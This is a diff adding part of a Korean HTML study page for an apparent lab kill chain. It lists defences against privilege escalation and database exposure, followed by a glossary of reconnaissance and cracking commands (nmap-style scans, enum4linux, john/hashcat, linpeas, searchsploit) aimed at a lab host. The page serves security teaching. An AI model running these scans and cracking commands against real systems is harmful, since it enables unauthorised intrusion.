+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🍃 NoSQL 무인증 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>MongoDB 인증 활성화 (--auth)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>bindIp: 127.0.0.1</b> — 외부 접근 완전 차단.</span></li>
+          <li class="def-item"><span class="def-icon">🧱</span><span class="def-text"><b>27017 포트 방화벽 — 내부망만 허용</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>DB 접근 감사 로그 활성화</b></span></li>
+        </ul></div></div>
+      </details>
+
+    </div><!-- /blueExt -->
+
+    <!-- ── 내부 권한 상승 방어 ── -->
+    <div class="tab-panel" id="blueInt">
+
+      <details class="kc-card" open>
+        <summary class="kc-head"><span class="kc-nm">(ALL) sudo 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>최소 권한 원칙</b> — 필요한 명령만 허용.</span></li>
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>NOPASSWD 제거</b> — 비밀번호 재인증 요구.</span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>sudoers 파일 주기적 감사</b></span></li>
+          <li class="def-item"><span class="def-icon">🔔</span><span class="def-text"><b>권한 변경 알림 설정</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">root로 쓰는 cat 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>sudo cat 규칙 제거</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>파일 접근은 ACL로 세밀하게 제어</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>sudo 로그 모니터링 (auth.log)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔔</span><span class="def-text"><b>민감 경로 접근 시 알림</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">느슨한 파일 권한 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>민감 파일 권한 0600(소유자 전용)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>정기적 권한 감사 (find / -perm)</b></span></li>
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>umask 설정 강화</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>새 파일 생성 시 기본 권한 제한</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">SUID 바이너리 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>불필요한 SUID 비트 제거 (chmod u-s)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>정기적 SUID 감사</b></span></li>
+          <li class="def-item"><span class="def-icon">🚫</span><span class="def-text"><b>커스텀 바이너리에 SUID 금지</b></span></li>
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>AppArmor/SELinux 프로필 적용</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">Cron job 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>cron 스크립트 소유자/권한 root 전용</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>스크립트 무결성 모니터링</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>cron 실행 로그 감시</b></span></li>
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>불필요한 cron 작업 제거</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">⏰ Cron 지속성 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>cron 스크립트 권한 0700 (root 전용)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>세계 쓰기 가능 파일 정기 점검</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>파일 무결성 모니터링 (AIDE/Tripwire)</b></span></li>
+          <li class="def-item"><span class="def-icon">🔔</span><span class="def-text"><b>shadow 파일 접근 알림 설정</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🐳 Docker 탈출 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>docker 그룹 최소 인원만 허용</b></span></li>
+          <li class="def-item"><span class="def-icon">🛡️</span><span class="def-text"><b>rootless Docker 모드 사용</b></span></li>
+          <li class="def-item"><span class="def-icon">🚫</span><span class="def-text"><b>컨테이너 볼륨 마운트 정책 제한</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>Docker 소켓 접근 모니터링</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">☀️ Solaris CDE 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🗑️</span><span class="def-text"><b>CDE 서비스 완전 비활성화</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>dtappgather SUID 비트 제거</b></span></li>
+          <li class="def-item"><span class="def-icon">🔄</span><span class="def-text"><b>Oracle/Solaris 최신 패치 적용</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>안티포렌식 대비 — 중앙 로그 + 무결성 모니터링</b></span></li>
+        </ul></div></div>
+      </details>
+
+      <details class="kc-card">
+        <summary class="kc-head"><span class="kc-nm">🗄️ MySQL UDF 방어</span></summary>
+        <div class="kc-body"><div class="def-section"><h4>🛡️ 방어 대책</h4><ul class="def-list">
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>MySQL 계정 최소 권한 (DBA 금지)</b></span></li>
+          <li class="def-item"><span class="def-icon">🚫</span><span class="def-text"><b>plugin_dir 쓰기 권한 제거</b></span></li>
+          <li class="def-item"><span class="def-icon">🔒</span><span class="def-text"><b>DB 접속 계정 설정 파일 권한 0600</b></span></li>
+          <li class="def-item"><span class="def-icon">🔑</span><span class="def-text"><b>비밀번호를 설정 파일에 평문 저장 금지 — vault 사용</b></span></li>
+          <li class="def-item"><span class="def-icon">👁️</span><span class="def-text"><b>UDF 생성·삭제 감사 로그</b></span></li>
+        </ul></div></div>
+      </details>
+
+    </div><!-- /blueInt -->
+  </div><!-- /panelBlue -->
+
+  <!-- ═══════════════════ 보조 도구 사전 ═══════════════════ -->
+  <h2 style="margin-top:40px;font-family:var(--display);font-weight:400;font-size:22px">🔧 보조 도구 사전</h2>
+  <p class="subtitle">킬체인에 직접 등장하지 않지만, 정찰·조사에 유용한 도구들.</p>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">ping / traceroute / hping3</span></summary><div class="codex-body">
+    <code>ping ubuntu-arena</code> — 대상 존재 확인 (ICMP echo)<br>
+    <code>traceroute ubuntu-arena</code> — 경로 추적 (hop 수·라우터)<br>
+    <code>hping3 -S -p 80 ubuntu-arena</code> — TCP SYN 패킷 전송, 방화벽 우회 테스트
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">netdiscover / masscan</span></summary><div class="codex-body">
+    <code>netdiscover -r 10.66.0.0/16</code> — ARP 스캔으로 같은 서브넷의 호스트 발견 (-p: 수동 모드)<br>
+    <code>masscan -p1-65535 ubuntu-arena --rate=1000</code> — 초고속 포트 스캔. nmap보다 빠르지만 정확도가 낮다.
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">sslscan / whatweb / wpscan</span></summary><div class="codex-body">
+    <code>sslscan ubuntu-arena</code> — SSL/TLS 설정, 인증서, 취약한 프로토콜 확인<br>
+    <code>whatweb ubuntu-arena</code> — 웹 서버 기술 스택 식별 (Apache, PHP 등)<br>
+    <code>wpscan --url ubuntu-arena</code> — WordPress 전용 취약점 스캔
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">whois / dig</span></summary><div class="codex-body">
+    <code>whois ubuntu-arena</code> — 도메인 등록 정보 (등록자, 네임서버, 만료일)<br>
+    <code>dig ubuntu-arena</code> — DNS 조회 (A/NS 레코드, DNS 서버)
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">nc (netcat) / telnet / smbclient</span></summary><div class="codex-body">
+    <code>nc -zv ubuntu-arena 22</code> — 포트 열림 확인 (-z: 스캔만, -v: 상세)<br>
+    <code>telnet ubuntu-arena 80</code> — 서비스 배너 확인<br>
+    <code>smbclient -L ubuntu-arena</code> — SMB 공유 목록 조회
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">rpcinfo / enum4linux / finger</span></summary><div class="codex-body">
+    <code>rpcinfo -p ubuntu-arena</code> — RPC 서비스 목록 (NFS 사전 확인)<br>
+    <code>enum4linux -a ubuntu-arena</code> — SMB/NetBIOS 종합 열거 (사용자·공유)<br>
+    <code>finger @ubuntu-arena</code> — 원격 사용자 정보 조회 (Morris Worm이 사용)
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">john / hashcat</span></summary><div class="codex-body">
+    <code>john --wordlist=rockyou.txt hash.txt</code> — 비밀번호 해시 오프라인 크래킹<br>
+    <code>hashcat -m 1800 -a 0 hash.txt rockyou.txt</code> — GPU 가속 해시 크래킹 (-m: 해시 타입)
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">linpeas / linenum</span></summary><div class="codex-body">
+    <code>linpeas</code> / <code>linenum</code> — Linux 권한 상승 자동 스캐너. SUID, cron, docker, MySQL, 사용자 정보 등을 한 번에 점검한다. 내부 침투 후 첫 번째로 실행할 도구.
+  </div></details>
+
+  <details class="codex-card"><summary class="codex-head"><span class="codex-nm">tcpdump / searchsploit</span></summary><div class="codex-body">
+    <code>tcpdump -i eth0</code> — 네트워크 패킷 캡처 (수동 정찰)<br>
+    <code>searchsploit apache 2.4</code> — Exploit-DB에서 공개 익스플로잇 검색
+  </div></details>
+
+</div><!-- /wrap -->
+
+<script>
+(function(){
+  const $ = s => document.querySelector(s);
+  const $$ = s => [...document.querySelectorAll(s)];
+
+  // 주 탭 (창/방패) 전환
+  $$('.main-tab').forEach(btn => btn.addEventListener('click', () => {
+    $$('.main-tab').forEach(b => b.classList.remove('on'));
+    btn.classList.add('on');
+    const t = btn.dataset.tab;
+    $('#panelRed').classList.toggle('show', t === 'red');
+    $('#panelBlue').classList.toggle('show', t === 'blue');
+  }));
+
+  // 하위 탭 (외부/내부) 전환 — 각 패널 독립
+  document.addEventListener('click', e => {
+    const btn = e.target.closest('.sub-tab');
+    if (!btn) return;
+    const panel = btn.closest('.tab-panel');
+    panel.querySelectorAll('.sub-tab').forEach(b => b.classList.remove('on'));
+    btn.classList.add('on');
+    const sub = btn.dataset.sub;
+    const prefix = panel.id === 'panelRed' ? 'red' : 'blue';
+    const extId = prefix + 'Ext', intId = prefix + 'Int';
+    document.getElementById(extId).classList.toggle('show', sub === 'ext');
+    document.getElementById(intId).classList.toggle('show', sub === 'int');
+  });
+})();
+</script>
+
+</body>
+</html>
